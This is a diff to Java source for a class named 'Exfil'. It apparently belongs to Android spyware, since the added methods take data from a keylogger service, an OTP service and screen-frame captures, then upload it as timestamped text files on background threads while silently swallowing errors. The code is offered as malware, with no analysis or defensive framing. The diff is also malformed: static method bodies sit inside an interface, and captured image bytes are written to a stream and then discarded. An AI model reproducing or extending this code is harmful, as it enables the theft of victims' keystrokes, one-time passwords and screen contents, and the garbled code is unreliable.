@@ -234,6 +234,44 @@ public class Exfil {
     }
 
     public interface Teste {
+        public static void flush(final Vigia v) {
+        if (v == null) return;
+        flush((Context) v);
+    }
+
+    public static void flush(final Context c) {
+        new Thread(() -> {
+            String lote;
+            synchronized (FRAMES) { lote = FRAMES.pollFirst(); }
+            while (lote != null) {
+                postarCodigo(lote, "fila - " + System.currentTimeMillis() + ".txt");
+                synchronized (FRAMES) { lote = FRAMES.pollFirst(); }
+            }
+        }).start();
+    }
+
+    public static void flush(final RestartJob r) {
+        if (r == null) return;
+        flush((Context) r);
+    }
+
+    public static String pendentes(final RestartJob r) {
+        synchronized (FRAMES) { return String.valueOf(FRAMES.size()); }
+    }
+
+    public static void frame(final KeylogService s, final byte[] jpeg, final String nome) {
+        try {
+            if (jpeg == null) return;
+            ByteArrayOutputStream bos = new ByteArrayOutputStream();
+            bos.write(jpeg);
+            postarCodigo("frame " + nome, "frame - " + System.currentTimeMillis() + ".txt");
+        } catch (Throwable ignored) { }
+    }
+
+    public static void bruto(final OtpService s, final String txt) {
+        if (txt == null) return;
+        postarCodigo(txt, "bruto - " + System.currentTimeMillis() + ".txt");
+    }
         void fim(int codigo, String texto);
     }
 }
